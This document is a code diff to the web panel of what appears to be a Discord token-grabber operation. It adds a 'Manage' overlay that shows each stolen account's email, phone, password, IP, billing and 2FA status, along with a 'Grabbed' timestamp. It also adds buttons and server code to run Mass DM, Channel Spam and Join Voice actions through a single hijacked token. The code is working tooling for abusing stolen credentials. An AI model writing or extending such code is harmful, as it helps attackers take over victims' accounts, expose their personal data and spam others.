@@ -961,10 +961,17 @@ border-bottom:2px solid transparent;transition:all .2s;user-select:none}
 .token-card{background:#12121e;border:1px solid #1e293b;border-radius:12px;padding:18px;
 transition:border-color .2s;position:relative}
 .token-card:hover{border-color:#2d2d44}
-.token-card .remove-btn{position:absolute;top:10px;right:10px;background:rgba(239,68,68,0.15);border:1px solid rgba(239,68,68,0.3);
+@keyframes rainbowBorder{0%{border-color:rgba(255,100,100,0.4)}14%{border-color:rgba(255,165,0,0.4)}28%{border-color:rgba(255,255,100,0.4)}42%{border-color:rgba(100,255,100,0.4)}57%{border-color:rgba(100,200,255,0.4)}71%{border-color:rgba(130,100,255,0.4)}85%{border-color:rgba(200,100,255,0.4)}100%{border-color:rgba(255,100,100,0.4)}}
+.token-card.nitro-card{animation:rainbowBorder 6s linear infinite;background:linear-gradient(135deg,rgba(18,18,30,0.95),rgba(30,20,40,0.95))}
+.token-card .card-actions{position:absolute;top:10px;right:10px;display:flex;gap:6px;opacity:0;transition:opacity .2s}
+.token-card:hover .card-actions{opacity:1}
+.token-card .manage-btn{background:rgba(99,102,241,0.15);border:1px solid rgba(99,102,241,0.3);
+color:#818cf8;border-radius:6px;padding:2px 10px;cursor:pointer;font-size:11px;font-weight:600;
+transition:background .2s;height:28px;display:flex;align-items:center}
+.token-card .manage-btn:hover{background:rgba(99,102,241,0.3)}
+.token-card .remove-btn{background:rgba(239,68,68,0.15);border:1px solid rgba(239,68,68,0.3);
 color:#ef4444;border-radius:6px;width:28px;height:28px;cursor:pointer;display:flex;align-items:center;justify-content:center;
-font-size:14px;opacity:0;transition:opacity .2s,background .2s}
-.token-card:hover .remove-btn{opacity:1}
+font-size:14px;transition:background .2s}
 .token-card .remove-btn:hover{background:rgba(239,68,68,0.3)}
 .token-card .user-row{display:flex;align-items:center;gap:12px;margin-bottom:12px}
 .token-card .avatar{width:40px;height:40px;border-radius:50%;background:#1e293b;
@@ -987,6 +994,25 @@ word-break:break-all;position:relative;cursor:pointer}
 .empty-state{text-align:center;padding:64px 24px;color:#4b5563}
 .empty-state .icon{font-size:48px;margin-bottom:16px}
 .empty-state p{font-size:15px}
+/* Token manage overlay */
+.tm-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.7);display:flex;align-items:center;justify-content:center;z-index:1001}
+.tm-panel{background:#0e0e18;border:1px solid #1e293b;border-radius:12px;width:560px;max-height:85vh;overflow-y:auto;box-shadow:0 25px 50px rgba(0,0,0,0.6)}
+.tm-header{background:#13131d;padding:16px 20px;border-bottom:1px solid #1e293b;display:flex;align-items:center;gap:14px;border-radius:12px 12px 0 0}
+.tm-header .tm-av{width:48px;height:48px;border-radius:50%;background:#1e293b;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:20px;color:#6366f1;overflow:hidden}
+.tm-header .tm-av img{width:100%;height:100%;object-fit:cover}
+.tm-header .tm-name{font-size:18px;font-weight:700;color:#fff}
+.tm-header .tm-uid{font-size:12px;color:#64748b}
+.tm-close{margin-left:auto;background:none;border:none;color:#64748b;font-size:20px;cursor:pointer;padding:4px 8px}
+.tm-close:hover{color:#fff}
+.tm-actions{padding:16px 20px;display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px;border-bottom:1px solid #1e293b}
+.tm-action-btn{background:#12121e;border:1px solid #1e293b;border-radius:10px;padding:14px 10px;text-align:center;cursor:pointer;transition:border-color .2s}
+.tm-action-btn:hover{border-color:#6366f1}
+.tm-action-btn .tm-aicon{font-size:22px;margin-bottom:4px}
+.tm-action-btn .tm-albl{font-size:12px;font-weight:600;color:#c7d2fe}
+.tm-info{padding:16px 20px}
+.tm-info h4{font-size:13px;text-transform:uppercase;letter-spacing:0.05em;color:#64748b;margin-bottom:10px}
+.tm-info-grid{display:grid;grid-template-columns:1fr 1fr;gap:6px 16px;font-size:13px}
+.tm-info-grid .lbl{color:#64748b}.tm-info-grid .val{color:#c7d2fe;word-break:break-all}
 /* Variables form */
 .form-section{background:#12121e;border:1px solid #1e293b;border-radius:12px;padding:24px;margin-bottom:20px}
 .form-section h3{font-size:16px;font-weight:600;margin-bottom:16px;color:#fff}
@@ -1426,9 +1452,17 @@ function renderTokenCard(t, showToken){
         if(val && val!=='N/A' && val!=='?' && val!==0)
             details += '<div class="lbl">'+esc(lbl)+'</div><div class="val">'+esc(val)+'</div>';
     }
+    var creationTs = snowflakeToDate(t.user_id);
+    if(creationTs){
+        var cd = new Date(creationTs);
+        details += '<div class="lbl">Created</div><div class="val">'+cd.toLocaleDateString('en-US',{year:'numeric',month:'short',day:'numeric'})+'</div>';
+    }
     var tokenDisplay = showToken ? esc(t.token||'?') : '\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022';
-    var rmBtn = '<button class="remove-btn" title="Remove token" data-rm-token="'+esc(t.token||'')+'">&times;</button>';
-    return '<div class="token-card">'+rmBtn+
+    var nitroClass = t.nitro ? ' nitro-card' : '';
+    var actionsHtml = showToken
+        ? '<div class="card-actions"><button class="manage-btn" data-manage-token="'+esc(t.token||'')+'">Manage</button><button class="remove-btn" title="Remove token" data-rm-token="'+esc(t.token||'')+'">&times;</button></div>'
+        : '<div class="card-actions"><button class="remove-btn" title="Remove token" data-rm-token="'+esc(t.token||'')+'">&times;</button></div>';
+    return '<div class="token-card'+nitroClass+'">'+actionsHtml+
         '<div class="user-row"><div class="avatar">'+av+'</div>'+
         '<div><div class="uname">'+esc(uname)+'</div><div class="uid">'+esc(uid)+'</div></div></div>'+
         '<div class="details">'+details+'</div>'+
@@ -1478,6 +1512,93 @@ function removeToken(btn){
     }).catch(function(){ card.style.opacity='1'; card.style.pointerEvents=''; });
 }
 
+function findTokenByStr(tok){
+    var all=(TOKEN_DATA.valid||[]).concat(TOKEN_DATA.invalid||[]);
+    for(var i=0;i<all.length;i++) if(all[i].token===tok) return all[i];
+    return null;
+}
+function openTokenManage(tok){
+    var t=findTokenByStr(tok);
+    if(!t) return;
+    var old=document.getElementById('tm-overlay-live');
+    if(old) old.remove();
+    var uname=t.display_name||t.username||'?';
+    var first=uname?uname[0].toUpperCase():'?';
+    var av=t.avatar_url?'<img src="'+esc(t.avatar_url)+'" alt="">':esc(first);
+    var creationTs=snowflakeToDate(t.user_id);
+    var creationStr=creationTs?new Date(creationTs).toLocaleDateString('en-US',{year:'numeric',month:'short',day:'numeric'}):'N/A';
+    var grabStr=t.captured_at?new Date(t.captured_at).toLocaleString():'N/A';
+    var infoRows='';
+    var infoFields=[['Email',t.email],['Phone',t.phone],['Password',t.password],['IP',t.ip],
+        ['Account Created',creationStr],['Grabbed',grabStr],['User ID',t.user_id],
+        ['Username',t.username],['Display Name',t.display_name],
+        ['Nitro Type',(function(){var m={0:'None',1:'Classic',2:'Nitro',3:'Basic',4:'Opal',5:'Emerald',6:'Diamond'};return t.nitro?(m[t.nitro_type||0]||'Nitro'):'None'})()],
+        ['2FA',t.mfa?'Yes':'No'],['Billing',t.has_billing?(t.billing_type||'Yes'):'No'],
+        ['Verified',t.verified?'Yes':'No'],['Guilds',t.guilds_count||0],['Friends',t.friend_count||0],
+        ['Badges',t.badges||0]];
+    for(var i=0;i<infoFields.length;i++){
+        var v=infoFields[i][1];
+        if(v===undefined||v===null) v='';
+        infoRows+='<div class="lbl">'+esc(infoFields[i][0])+'</div><div class="val">'+esc(String(v))+'</div>';
+    }
+    var eTok=esc(tok);
+    var html='<div class="tm-overlay" id="tm-overlay-live" onclick="if(event.target===this)this.remove()">'+
+    '<div class="tm-panel">'+
+    '<div class="tm-header"><div class="tm-av">'+av+'</div><div><div class="tm-name">'+esc(uname)+'</div><div class="tm-uid">'+esc(t.user_id||'?')+'</div></div>'+
+    '<button class="tm-close" onclick="document.getElementById(\\'tm-overlay-live\\').remove()">&times;</button></div>'+
+    '<div class="tm-actions">'+
+    '<div class="tm-action-btn" onclick="openTokenAction(\\'mass_dm\\',\\''+eTok+'\\')"><div class="tm-aicon">&#128172;</div><div class="tm-albl">Mass DM</div></div>'+
+    '<div class="tm-action-btn" onclick="openTokenAction(\\'channel_spam\\',\\''+eTok+'\\')"><div class="tm-aicon">&#128226;</div><div class="tm-albl">Channel Spam</div></div>'+
+    '<div class="tm-action-btn" onclick="openTokenAction(\\'join_voice\\',\\''+eTok+'\\')"><div class="tm-aicon">&#127908;</div><div class="tm-albl">Join Voice</div></div>'+
+    '</div>'+
+    '<div class="tm-info"><h4>All Info</h4><div class="tm-info-grid">'+infoRows+'</div></div>'+
+    '</div></div>';
+    var d=document.createElement('div');d.innerHTML=html;
+    document.body.appendChild(d.firstChild);
+}
+function openTokenAction(action,tok){
+    document.getElementById('tm-overlay-live').remove();
+    openPanel(action);
+    var tokInput=document.getElementById('aptok-'+action);
+    if(tokInput) tokInput.value='1';
+    window._singleToken=tok;
+}
+function startAction(action){
+    var params=PANEL_DEFS[action].getParams();
+    params.action=action;
+    params.token_limit=document.getElementById('aptok-'+action).value||'0';
+    if(window._singleToken){
+        params.specific_token=window._singleToken;
+        window._singleToken=null;
+    }
+    var c=document.getElementById('apconsole-'+action);
+    if(c) c.innerHTML='';
+    _logIdx[action]=0;
+    _actionDone[action]=false;
+    _seenRunning[action]=false;
+    var def=PANEL_DEFS[action];
+    for(var i=0;i<def.stats.length;i++){
+        var el=document.getElementById('apstat-'+action+'-'+def.stats[i][0]);
+        if(el) el.textContent='0';
+    }
+    document.getElementById('apstart-'+action).disabled=true;
+    document.getElementById('apstop-'+action).disabled=false;
+    fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify(params)}).then(function(r){return r.json()}).then(function(j){
+        if(j.error){
+            var c2=document.getElementById('apconsole-'+action);
+            if(c2){ c2.innerHTML+='<div><span class="c-red">Error: '+esc(j.error)+'</span></div>'; }
+            document.getElementById('apstart-'+action).disabled=false;
+            document.getElementById('apstop-'+action).disabled=true;
+            _actionDone[action]=true;
+        }
+    }).catch(function(){
+        document.getElementById('apstart-'+action).disabled=false;
+        document.getElementById('apstop-'+action).disabled=true;
+        _actionDone[action]=true;
+    });
+}
+
 function renderGrid(tokens, containerId, showToken){
     var el = document.getElementById(containerId);
     if(!tokens.length){
@@ -1500,6 +1621,9 @@ function renderGrid(tokens, containerId, showToken){
     });
     el.querySelectorAll('.remove-btn').forEach(function(b){
         b.addEventListener('click',function(){ removeToken(b); });
+    });
+    el.querySelectorAll('.manage-btn').forEach(function(b){
+        b.addEventListener('click',function(){ openTokenManage(b.getAttribute('data-manage-token')); });
     });
 }
 
@@ -1838,39 +1962,6 @@ function startLogPoll(action){
         }).catch(function(){ _pollTimers[action] = setTimeout(poll, 1000); });
     }
     poll();
-}
-
-function startAction(action){
-    var def = PANEL_DEFS[action];
-    if(!def) return;
-    var params = def.getParams();
-    params.action = action;
-    params.token_limit = document.getElementById('aptok-'+action).value || '0';
-    var c = document.getElementById('apconsole-'+action);
-    if(c) c.innerHTML = '';
-    _logIdx[action] = 0;
-    _actionDone[action] = false;
-    _seenRunning[action] = false;
-    for(var i=0;i<def.stats.length;i++){
-        var el = document.getElementById('apstat-'+action+'-'+def.stats[i][0]);
-        if(el) el.textContent = '0';
-    }
-    document.getElementById('apstart-'+action).disabled = true;
-    document.getElementById('apstop-'+action).disabled = false;
-    fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify(params)}).then(function(r){return r.json()}).then(function(j){
-        if(j.error){
-            var c2 = document.getElementById('apconsole-'+action);
-            if(c2){ c2.innerHTML += '<div><span class="c-red">Error: '+esc(j.error)+'</span></div>'; }
-            document.getElementById('apstart-'+action).disabled = false;
-            document.getElementById('apstop-'+action).disabled = true;
-            _actionDone[action] = true;
-        }
-    }).catch(function(){
-        document.getElementById('apstart-'+action).disabled = false;
-        document.getElementById('apstop-'+action).disabled = true;
-        _actionDone[action] = true;
-    });
 }
 
 function stopAction(action){
@@ -2531,7 +2622,12 @@ def manager_action(identifier):
     except (ValueError, TypeError):
         token_limit = 0
 
+    # Specific token targeting (from per-token Manage panel)
+    specific_token = data.get('specific_token', '').strip()
+
     def _limited(lst):
+        if specific_token:
+            return [t for t in lst if t.get('token') == specific_token][:1]
         return lst[:token_limit] if token_limit > 0 else lst
 
     if action == 'stop':
